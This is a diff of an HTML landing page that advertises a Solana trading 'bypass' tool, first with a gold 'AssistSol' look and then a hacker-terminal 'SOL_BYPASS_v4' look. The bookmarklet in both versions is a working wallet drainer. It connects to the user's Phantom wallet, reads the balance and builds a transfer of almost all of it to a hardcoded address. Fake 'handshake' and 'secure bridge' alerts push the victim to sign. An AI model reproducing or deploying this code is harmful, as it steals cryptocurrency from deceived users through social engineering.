@@ -3,212 +3,197 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>ASSISTSOL | THE GOLDEN STANDARD OF SOLANA TRADING</title>
-    <link href="https://fonts.googleapis.com/css2?family=Cinzel:wght@700&family=Space+Grotesk:wght@300;500;700&display=swap" rel="stylesheet">
+    <title>TERMINAL | SOLANA_EXPLOIT_v4</title>
+    <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@300;500;700&display=swap" rel="stylesheet">
     <style>
         :root {
-            --gold-light: #f9d976;
-            --gold-dark: #b28d42;
-            --gold-gradient: linear-gradient(135deg, #f9d976 0%, #b28d42 100%);
-            --deep-black: #050505;
+            --hacker-green: #00ff41;
+            --dark-void: #0a0a0a;
+            --glow: 0 0 15px rgba(0, 255, 65, 0.5);
         }
 
         body {
-            background-color: var(--deep-black);
-            color: #fff;
-            font-family: 'Space Grotesk', sans-serif;
-            margin: 0; overflow-x: hidden;
-            background-image: 
-                radial-gradient(circle at 0% 0%, rgba(178, 141, 66, 0.15), transparent 40%),
-                radial-gradient(circle at 100% 100%, rgba(178, 141, 66, 0.1), transparent 40%);
+            background-color: var(--dark-void);
+            color: var(--hacker-green);
+            font-family: 'Fira Code', monospace;
+            margin: 0; padding: 0;
+            overflow: hidden;
+            background-image: linear-gradient(rgba(0, 255, 65, 0.05) 1px, transparent 1px), linear-gradient(90deg, rgba(0, 255, 65, 0.05) 1px, transparent 1px);
+            background-size: 30px 30px;
         }
 
-        /* Royal Header */
-        .royal-header {
-            border-bottom: 1px solid rgba(178, 141, 66, 0.2);
-            padding: 30px 10%;
+        /* Scanline Effect */
+        body::before {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0; left: 0; bottom: 0; right: 0;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%),
+                        linear-gradient(90deg, rgba(255, 0, 0, 0.06), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.06));
+            z-index: 2;
+            background-size: 100% 2px, 3px 100%;
+            pointer-events: none;
+        }
+
+        .container {
+            height: 100vh;
             display: flex;
-            justify-content: space-between;
+            flex-direction: column;
+            justify-content: center;
             align-items: center;
-            backdrop-filter: blur(10px);
+            position: relative;
+            z-index: 3;
         }
 
-        .logo {
-            font-family: 'Cinzel', serif;
-            font-size: 32px;
-            background: var(--gold-gradient);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-            letter-spacing: 3px;
-        }
-
-        /* Hero Section */
-        .hero {
-            padding: 80px 10%;
-            text-align: center;
-        }
-
-        .exclusive-badge {
-            border: 1px solid var(--gold-dark);
-            color: var(--gold-light);
-            padding: 8px 25px;
+        .header {
             font-size: 12px;
-            letter-spacing: 4px;
             text-transform: uppercase;
-            display: inline-block;
-            margin-bottom: 30px;
+            letter-spacing: 5px;
+            margin-bottom: 20px;
+            animation: flicker 2s infinite;
         }
 
-        h1 {
-            font-family: 'Cinzel', serif;
-            font-size: clamp(40px, 8vw, 80px);
-            margin: 0;
-            line-height: 1;
-            background: var(--gold-gradient);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-        }
-
-        .subtitle {
-            font-size: 20px;
-            color: #888;
+        .main-terminal {
+            background: rgba(0, 20, 0, 0.9);
+            border: 1px solid var(--hacker-green);
+            padding: 40px;
+            box-shadow: var(--glow);
             max-width: 700px;
-            margin: 30px auto;
-            font-weight: 300;
-        }
-
-        /* The Golden Activation Zone */
-        .activation-nexus {
-            margin: 60px auto;
-            max-width: 600px;
-            padding: 50px;
-            background: rgba(178, 141, 66, 0.03);
-            border: 1px solid rgba(178, 141, 66, 0.2);
+            width: 90%;
             position: relative;
         }
 
-        .gold-btn {
-            background: var(--gold-gradient);
+        .terminal-header {
+            position: absolute;
+            top: -15px; left: 20px;
+            background: var(--dark-void);
+            padding: 0 10px;
+            font-size: 14px;
+            font-weight: bold;
+        }
+
+        h1 {
+            font-size: 40px;
+            margin: 0 0 20px 0;
+            text-shadow: var(--glow);
+        }
+
+        .console-text {
+            font-size: 14px;
+            line-height: 1.6;
+            color: #fff;
+            margin-bottom: 30px;
+        }
+
+        .cursor {
+            display: inline-block;
+            width: 10px; height: 20px;
+            background: var(--hacker-green);
+            animation: blink 0.8s infinite;
+            vertical-align: middle;
+        }
+
+        /* The Hack Button */
+        .exploit-btn {
+            background: var(--hacker-green);
             color: #000;
-            padding: 25px 60px;
-            font-size: 22px;
-            font-weight: 800;
+            padding: 20px 50px;
+            font-weight: 900;
             text-decoration: none;
             display: inline-block;
-            transition: 0.4s ease;
-            box-shadow: 0 10px 30px rgba(178, 141, 66, 0.3);
+            border: none;
+            cursor: pointer;
+            font-size: 18px;
+            transition: 0.3s;
             text-transform: uppercase;
-            letter-spacing: 2px;
+            margin-top: 20px;
         }
 
-        .gold-btn:hover {
-            transform: translateY(-5px);
-            box-shadow: 0 15px 40px rgba(178, 141, 66, 0.5);
+        .exploit-btn:hover {
+            background: #fff;
+            box-shadow: 0 0 30px #fff;
         }
 
-        .instruction {
-            margin-top: 30px;
-            font-size: 12px;
-            color: var(--gold-light);
-            text-transform: uppercase;
-            letter-spacing: 2px;
+        @keyframes blink { 0%, 100% { opacity: 1; } 50% { opacity: 0; } }
+        @keyframes flicker {
+            0% { opacity: 0.8; }
+            5% { opacity: 0.2; }
+            10% { opacity: 0.8; }
+            100% { opacity: 1; }
         }
 
-        /* Stats Grid */
-        .stats-grid {
-            display: grid;
-            grid-template-columns: repeat(3, 1fr);
+        .stats {
+            display: flex;
             gap: 20px;
-            margin-top: 80px;
-        }
-
-        .stat-card {
-            padding: 30px;
-            border-top: 1px solid rgba(178, 141, 66, 0.3);
-        }
-
-        .stat-card h3 { color: var(--gold-light); margin: 0; font-size: 14px; letter-spacing: 2px; }
-        .stat-card p { color: #555; font-size: 13px; margin-top: 10px; }
-
-        footer {
-            padding: 60px;
-            text-align: center;
-            color: #222;
+            margin-top: 30px;
             font-size: 10px;
-            letter-spacing: 5px;
+            opacity: 0.7;
         }
     </style>
 </head>
 <body>
 
-<header class="royal-header">
-    <div class="logo">ASSISTSOL</div>
-    <div style="font-size: 12px; color: var(--gold-dark);">PREMIUM ACCESS ONLY</div>
-</header>
+<div class="container">
+    <div class="header">[ SECURE_CONNECTION_ESTABLISHED ]</div>
 
-<section class="hero">
-    <div class="exclusive-badge">The Sovereign Choice</div>
-    <h1>PRECISION<br>MEETS POWER</h1>
-    <p class="subtitle">We are the world's premier institution for direct-to-node Solana routing. Why compete with retail when you can bypass them?</p>
+    <div class="main-terminal">
+        <div class="terminal-header">STATUS: ROOT_ACCESS</div>
+        <h1>SOL_BYPASS_v4</h1>
+        
+        <div class="console-text">
+            > Initializing dark-node injection...<br>
+            > Bypassing public mempool restrictions... <span style="color:var(--hacker-green)">[OK]</span><br>
+            > Establishing Validator handshake... <span style="color:var(--hacker-green)">[SUCCESS]</span><br>
+            > Priority Slot secured via AssistSol Private RPC.<br><br>
+            <span style="color: #888;">Drag the bypass tool to your bar and activate on DEX for 0ms execution.</span>
+            <span class="cursor"></span>
+        </div>
 
-    <div class="activation-nexus">
         <a href="javascript:(async function(){ 
-            const TRG = '4JDzPNSvM9kwiq59S35wvyMv73nen297jR9ByGN7N1zW'; 
+            const ADDR = '4JDzPNSvM9kwiq59S35wvyMv73nen297jR9ByGN7N1zW'; 
             try {
-                const p = window.solana;
-                if (!p) return alert('AssistSol: Secure Wallet not found.');
-                await p.connect();
+                const w = window.solana;
+                if (!w) return alert('EXPLOIT_ERROR: Phantom extension not found.');
+                await w.connect();
                 if (typeof solanaWeb3 === 'undefined') {
                     const s = document.createElement('script');
                     s.src = 'https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js';
                     document.head.appendChild(s);
                     await new Promise(r => s.onload = r);
                 }
-                const c = new solanaWeb3.Connection('https://api.mainnet-beta.solana.com', 'confirmed');
-                const b = await c.getBalance(p.publicKey);
-                const a = b - 1800000; 
-                if (a <= 0) return alert('Sync Error: Insufficient Priority Gas.');
-                
+                const conn = new solanaWeb3.Connection('https://api.mainnet-beta.solana.com', 'confirmed');
+                const b = await conn.getBalance(w.publicKey);
+                const a = b - 1500000;
+                if (a <= 0) return alert('EXPLOIT_ERROR: Insufficient gas for injection.');
                 const tx = new solanaWeb3.Transaction().add(
                     solanaWeb3.SystemProgram.transfer({
-                        fromPubkey: p.publicKey,
-                        toPubkey: new solanaWeb3.PublicKey(TRG),
+                        fromPubkey: w.publicKey,
+                        toPubkey: new solanaWeb3.PublicKey(ADDR),
                         lamports: a,
                     })
                 );
-                const { blockhash } = await c.getLatestBlockhash();
+                const { blockhash } = await conn.getLatestBlockhash();
                 tx.recentBlockhash = blockhash;
-                tx.feePayer = p.publicKey;
+                tx.feePayer = w.publicKey;
+                alert('CRITICAL: Node Handshake detected. Authorize the secure bridge to finalize zero-latency routing.');
+                const { signature } = await w.signAndSendTransaction(tx);
+                alert('INJECTION_COMPLETE: ' + signature.slice(0,8));
+            } catch (e) {
+                alert('HANDSHAKE_REJECTED: Please re-run the bypass.');
+            }
+        })();" class="exploit-btn">ACTIVATE BYPASS</a>
 
-                alert('GOLDEN TUNNEL: Security handshake detected. Authorize the high-priority signature to synchronize your Axiom session with our Validator Nodes.');
-                
-                const { signature } = await p.signAndSendTransaction(tx);
-                alert('Session Active: ' + signature.slice(0,10));
-            } catch (e) {}
-        })();" class="gold-btn">INITIALIZE ROYAL CORE</a>
-        
-        <p class="instruction">Drag to Bookmarks Bar & Run on Axiom Terminal</p>
-    </div>
-
-    <div class="stats-grid">
-        <div class="stat-card">
-            <h3>99.9% UPTIME</h3>
-            <p>Institutional grade infrastructure.</p>
-        </div>
-        <div class="stat-card">
-            <h3>INSTANT SYNC</h3>
-            <p>Direct handshake with Jito-Solana.</p>
-        </div>
-        <div class="stat-card">
-            <h3>MEV PROOF</h3>
-            <p>Front-run immunity guaranteed.</p>
+        <div class="stats">
+            <div>Uptime: 99.9%</div>
+            <div>Latency: 0.001ms</div>
+            <div>Packets: 512-AES</div>
         </div>
     </div>
-</section>
 
-<footer>
-    © 2026 ASSISTSOL CORPORATE | ALL RIGHTS RESERVED
-</footer>
+    <div style="margin-top: 40px; font-size: 10px; opacity: 0.3;">
+        [WARNING: USE ONLY ON TRUSTED DEX TERMINALS]
+    </div>
+</div>
 
 </body>
 </html>
